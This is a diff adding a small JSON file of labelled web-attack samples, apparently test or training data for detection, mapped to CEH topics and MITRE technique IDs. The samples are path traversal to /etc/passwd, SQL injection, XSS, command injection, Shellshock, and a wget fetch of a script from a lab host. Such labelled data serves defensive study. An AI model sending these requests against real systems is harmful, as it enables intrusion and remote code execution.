@@ -1,0 +1,9 @@
+[
+  {"name": "lfi-passwd", "text": "GET /download?file=../../../etc/passwd", "ceh": "Web server attacks", "technique": "T1190"},
+  {"name": "sqli-union", "text": "GET /item?id=1 union select user,pass from users", "ceh": "SQL injection", "technique": "T1190"},
+  {"name": "xss-script", "text": "GET /search?q=<script>alert(1)</script>", "ceh": "Web app hacking", "technique": "T1189"},
+  {"name": "cmd-cat", "text": "GET /ping?host=127.0.0.1; cat /etc/hostname", "ceh": "Web app hacking", "technique": "T1059"},
+  {"name": "sqli-or", "text": "POST /login user=admin' or 1=1--", "ceh": "SQL injection", "technique": "T1190"},
+  {"name": "shellshock", "text": "GET /cgi-bin/test.cgi UA:() { :;}; echo vulnerable", "ceh": "Web server attacks", "technique": "T1190"},
+  {"name": "rce-wget-lab", "text": "GET /run?c=wget http://10.0.0.5/lab.sh", "ceh": "Web app hacking", "technique": "T1105"}
+]
